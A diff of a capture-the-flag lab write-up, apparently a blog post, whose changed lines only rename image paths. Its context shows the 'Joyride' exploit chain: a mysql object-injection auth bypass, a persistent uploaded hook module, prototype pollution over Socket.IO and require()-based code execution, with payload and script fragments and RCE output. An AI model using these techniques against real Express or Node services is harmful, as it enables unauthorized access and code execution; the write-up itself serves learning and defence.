@@ -53,7 +53,7 @@
 <p>First move on any app like this: grab the client JavaScript and read it. The login page calls out to an API, so that API is documented <em>somewhere</em>, and "somewhere" is almost always the bundle.</p>
 <pre><code class="language-http">GET /assets/app.js</code></pre>
 <p>And there it is. The whole auth scheme and the route list, right in the open.</p>
-<p><img alt="The client bundle, with X-Api-Token in plain sight" src="/blog/joyride-fundscope/01-bundle.png" /></p>
+<p><img alt="The client bundle, with X-Api-Token in plain sight" src="/blog/joyride/01-bundle.png" /></p>
 <p>A few things fall out of this:</p>
 <ul>
 <li><strong>Auth</strong> is an <code>apiToken</code> query parameter, or an <code>X-Api-Token</code> header.</li>
@@ -71,29 +71,29 @@ GET /api/dashboard/jobs?apiToken=1         -&gt; 403 Session undefined
 GET /api/dashboard/jobs?apiToken[x]=1      -&gt; 500 Unknown column 'x'
 GET /api/dashboard/jobs?apiToken[token]=1  -&gt; 200</code></pre>
 <p>No param at all, and the middleware rejects us before it even touches the database.</p>
-<p><img alt="No token: 403 Forbidden" src="/blog/joyride-fundscope/02a-no-token.png" /></p>
+<p><img alt="No token: 403 Forbidden" src="/blog/joyride/02a-no-token.png" /></p>
 <p>Give it a plain string and now the query actually runs, finds nothing, and says so, <code>403 Session undefined</code>. Different error, different code path. The query executed.</p>
-<p><img alt="apiToken=1: the query ran and matched nothing" src="/blog/joyride-fundscope/02b-session-undefined.png" /></p>
+<p><img alt="apiToken=1: the query ran and matched nothing" src="/blog/joyride/02b-session-undefined.png" /></p>
 <p>Now the fun one. <code>apiToken[x]=1</code>. Express parses bracket notation into an object, so <code>req.query.apiToken</code> becomes <code>{ x: "1" }</code>. That object gets handed to the <code>mysql</code> driver, which (this is the bug) serializes an object into the SQL instead of treating it as a string. So <code>x</code> gets read as a <strong>column name</strong>, there's no column <code>x</code>, and the database yells <code>Unknown column 'x'</code>.</p>
-<p><img alt="The bad-column oracle: Unknown column 'x'" src="/blog/joyride-fundscope/02-oracle.png" /></p>
+<p><img alt="The bad-column oracle: Unknown column 'x'" src="/blog/joyride/02-oracle.png" /></p>
 <p>That error is a gift, an oracle confirming the driver parses our object into the query. So what if we pick a column that <em>does</em> exist? Swap <code>x</code> for <code>token</code>. Now the object is <code>{ token: "1" }</code>, and it serializes into something like <code>token = `token` = '1'</code>. That expression collapses to a boolean per row, the column gets coerced, and the net effect is every row matches. <code>LIMIT 1</code> grabs the first session it finds, the admin's. And we're in.</p>
-<p><img alt="The bypass lands: 200, and we're admin@brightwater" src="/blog/joyride-fundscope/03-bypass.png" /></p>
+<p><img alt="The bypass lands: 200, and we're admin@brightwater" src="/blog/joyride/03-bypass.png" /></p>
 <p><code>"user":"admin@brightwater"</code>. We rode the admin's session with two brackets and never knew a token.</p>
 <p>Holdings is behind the same check, so the same trick reads it:</p>
 <pre><code class="language-http">GET /api/holdings?apiToken[token]=1</code></pre>
 <p>Three positions come back. Two are decoys (<code>core position</code>, <code>hedge</code>). The third, the "Internal settlement account" row, has <strong>FLAG1</strong> in its <code>note</code> field.</p>
-<p><img alt="Flag 1, tucked into a holding's note field" src="/blog/joyride-fundscope/04-flag1.png" /></p>
+<p><img alt="Flag 1, tucked into a holding's note field" src="/blog/joyride/04-flag1.png" /></p>
 <h2>Flag 2, part one: finding the door (and the lock on it)</h2>
 <p>Flag 2 wants code execution, and the lead is in the admin route. <code>/api/admin/models</code> takes a <code>tenant</code> parameter. Feed it something and watch it choke:</p>
 <pre><code class="language-http">GET /api/admin/models?tenant=demo&amp;apiToken[token]=1</code></pre>
 <pre><code class="language-text">Cannot find module '/app/sql/hooks/demo.hook.js'</code></pre>
-<p><img alt="The admin route leaks a require() path built from our tenant value" src="/blog/joyride-fundscope/05-require-path.png" /></p>
+<p><img alt="The admin route leaks a require() path built from our tenant value" src="/blog/joyride/05-require-path.png" /></p>
 <p>Read that carefully. The server does <code>require()</code> on a path it builds from <code>tenant</code>:</p>
 <pre><code class="language-javascript">require(path.resolve('/app/sql/hooks', opts.tenant + '.hook.js'))</code></pre>
 <p>If we control <code>opts.tenant</code>, we control which file gets <code>require()</code>d. And an attacker-controlled <code>require()</code> is just RCE wearing a trench coat, <code>require</code> runs the module body on load. So we plant a <code>.js</code> file somewhere, point <code>tenant</code> at it, done.</p>
 <p>Except the direct parameter is locked, validated against <code>^[a-z0-9]{1,16}$</code>:</p>
 <pre><code class="language-text">GET /api/admin/models?tenant=../x&amp;apiToken[token]=1  -&gt; 400 invalid tenant</code></pre>
-<p><img alt="The tenant param itself is regex-locked, no traversal here" src="/blog/joyride-fundscope/05b-regex-guard.png" /></p>
+<p><img alt="The tenant param itself is regex-locked, no traversal here" src="/blog/joyride/05b-regex-guard.png" /></p>
 <p>So the parameter we can see is a dead end. That <code>400</code> is the nudge: if we can't set <code>tenant</code> directly, we set it <em>some other way</em>. Hold that thought.</p>
 <h2>Flag 2, part two: the upload that "fails" on purpose</h2>
 <p>We need our own <code>.js</code> file on disk. The app has <code>/api/import/upload</code>, so let's see how carelessly it handles that.</p>
@@ -117,9 +117,9 @@ try { delete Object.prototype.tenant; } catch(e){}
 throw new Error('LAB-RCE ' + out);
 ------rce--</code></pre>
 <p>Fire it, and you get the <code>302</code> to <code>/logout?reason=expired</code>. Looks like a failure. It isn't.</p>
-<p><img alt="The upload 302s to /logout, looks like it failed, but the file is already on disk" src="/blog/joyride-fundscope/06-upload-302.png" /></p>
+<p><img alt="The upload 302s to /logout, looks like it failed, but the file is already on disk" src="/blog/joyride/06-upload-302.png" /></p>
 <p>How do we <em>know</em> the file stuck around? Send the exact same upload again. This time the exclusive-create write hits a file that already exists and errors with <code>EEXIST</code>, naming the full path:</p>
-<p><img alt="Re-upload: EEXIST proves the file persisted" src="/blog/joyride-fundscope/07-eexist.png" /></p>
+<p><img alt="Re-upload: EEXIST proves the file persisted" src="/blog/joyride/07-eexist.png" /></p>
 <p><code>EEXIST: file already exists, open '/app/.tmp/uploads/rce.hook.js'</code>. The cleanup got skipped exactly like we hoped. Our module is parked on disk. We just can't set <code>tenant</code> through the front door, so we go through the prototype.</p>
 <h2>Flag 2, part three: polluting the prototype over Socket.IO</h2>
 <p>Remember that <code>subscribe</code> event from the bundle? The handler merges our JSON into a defaults object using lodash's <code>defaultsDeep</code>:</p>
@@ -159,7 +159,7 @@ throw new Error('LAB-RCE ' + out);`;
   console.log("[3] RCE output:\n" + (r.message || JSON.stringify(r)));
 })();</code></pre>
 <p>And there it is.</p>
-<p><img alt="RCE output: code execution as uid 10001, and Flag 2" src="/blog/joyride-fundscope/09-flag2-rce.png" /></p>
+<p><img alt="RCE output: code execution as uid 10001, and Flag 2" src="/blog/joyride/09-flag2-rce.png" /></p>
 <pre><code class="language-text">LAB-RCE uid=10001 gid=10001 groups=10001
 &lt;hostname&gt;
 __FLAG__
@@ -168,7 +168,7 @@ __FLAG__</code></pre>
 <p>One honesty note: it runs as <code>uid=10001</code>, not root. Still code execution, still the flag, the container drops privileges, which is the right call by whoever built this.</p>
 <h2>The whole chain on one screen</h2>
 <p>One stolen session, one file that refuses to get cleaned up, one polluted prototype. The whole path from bundle to flag:</p>
-<p><img alt="Joyride exploit chain from client bundle to RCE" src="/blog/joyride-fundscope/joyride-chain.svg" /></p>
+<p><img alt="Joyride exploit chain from client bundle to RCE" src="/blog/joyride/joyride-chain.svg" /></p>
 <h2>Wrap-up</h2>
 <p>That's Joyride. Start to finish it's a clean chain: a leaked bundle points you at the API, a <code>mysql</code> driver that reads objects as SQL hands you the admin session, an upload that "fails" upward leaves a file on disk, and a no-auth Socket.IO handler lets you pollute your way into a <code>require()</code> you were never supposed to reach.</p>
 <p>What I liked is how every lock had a second door. The <code>tenant</code> regex looks airtight until you realize you don't need to beat it, you poison the prototype the value is read from. That pivot, from "this parameter is validated" to "so I'll set it from somewhere else entirely," is the whole challenge in miniature.</p>
